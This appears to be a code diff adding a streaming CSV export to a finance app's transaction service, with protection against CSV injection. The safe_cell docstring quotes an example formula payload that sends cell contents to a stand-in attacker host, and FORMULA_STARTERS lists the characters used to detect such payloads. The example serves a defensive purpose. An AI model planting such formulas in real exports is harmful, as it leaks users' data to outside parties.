@@ -16,15 +16,25 @@ ownership bug even though they can't READ that category. Every id that
 comes from the client must be checked, not only the id in the URL.
 """
 
+import csv
+import io
 import uuid
+from collections.abc import Iterator
 from datetime import UTC, datetime
+from zoneinfo import ZoneInfo
 
 from sqlalchemy.orm import Session
 
 from app.core.exceptions import NotFoundError
 from app.models import Transaction, User
 from app.repositories import TransactionRepository
-from app.schemas import TransactionCreate, TransactionFilters, TransactionListResponse, TransactionUpdate
+from app.schemas import (
+    TransactionCreate,
+    TransactionFilters,
+    TransactionListResponse,
+    TransactionMatchFilters,
+    TransactionUpdate,
+)
 from app.services.rules import ensure_type_matches_category, get_own_account, get_own_category
 
 
@@ -104,3 +114,75 @@ class TransactionService:
         transaction = self.get_transaction(transaction_id)
         self.transaction_repository.delete(transaction)
         self.db.commit()
+
+    # ---------------------------------------------------------------- EXPORT
+
+    def export_csv(self, filters: TransactionMatchFilters) -> Iterator[str]:
+        """
+        The matching transactions as CSV text, produced PIECE BY PIECE (Phase 7).
+
+        This is a GENERATOR: each `yield` hands one chunk to StreamingResponse,
+        which sends it to the client straight away. The first rows are on their
+        way before the last ones are even read from the database.
+
+            date,title,type,amount,currency,category,account,note,id
+            2026-11-05 17:00,Grocery market,EXPENSE,84.20,USD,Food,Cash,,9f1c...
+
+        Choices worth knowing:
+          - Dates in the USER'S time zone ("2026-11-05 17:00"): the file is
+            for humans and spreadsheets, not for another API.
+          - Amounts as plain decimal text ("84.20"), never floats.
+          - A UTF-8 BOM first, so Excel shows "Café" and Urdu text correctly.
+          - Text cells are protected against CSV INJECTION (see safe_cell).
+          - Rows are batched (CHUNK_ROWS per yield): one network write per row
+            would be slow, one write for everything would defeat streaming.
+        """
+        zone = ZoneInfo(self.user.time_zone)
+        buffer = io.StringIO()
+        writer = csv.writer(buffer)
+
+        yield "\ufeff"  # BOM: tells Excel "this file is UTF-8"
+        writer.writerow(["date", "title", "type", "amount", "currency", "category", "account", "note", "id"])
+
+        rows_in_buffer = 0
+        for row in self.transaction_repository.stream_for_export(self.user.id, filters):
+            writer.writerow(
+                [
+                    row.occurred_at.astimezone(zone).strftime("%Y-%m-%d %H:%M"),
+                    safe_cell(row.title),
+                    row.type,
+                    f"{row.amount:.2f}",
+                    row.currency,
+                    safe_cell(row.category_name),
+                    safe_cell(row.account_name),
+                    safe_cell(row.note or ""),
+                    row.id,
+                ]
+            )
+            rows_in_buffer = rows_in_buffer + 1
+            if rows_in_buffer >= CHUNK_ROWS:
+                yield buffer.getvalue()
+                buffer.seek(0)
+                buffer.truncate(0)  # empty the buffer and reuse it
+                rows_in_buffer = 0
+
+        yield buffer.getvalue()  # the last, partly filled chunk (or just the header)
+
+
+CHUNK_ROWS = 200
+
+# A spreadsheet treats a cell starting with one of these as a FORMULA.
+FORMULA_STARTERS = ("=", "+", "-", "@", "\t", "\r")
+
+
+def safe_cell(text: str) -> str:
+    """
+    CSV INJECTION protection (OWASP). A transaction titled
+        =HYPERLINK("http://evil.example?d="&A1, "Click")
+    would run as a formula when the CSV is opened in Excel. Putting a
+    single quote in front makes the spreadsheet show it as plain text.
+    """
+    if text.startswith(FORMULA_STARTERS):
+        return "'" + text
+    return text
+
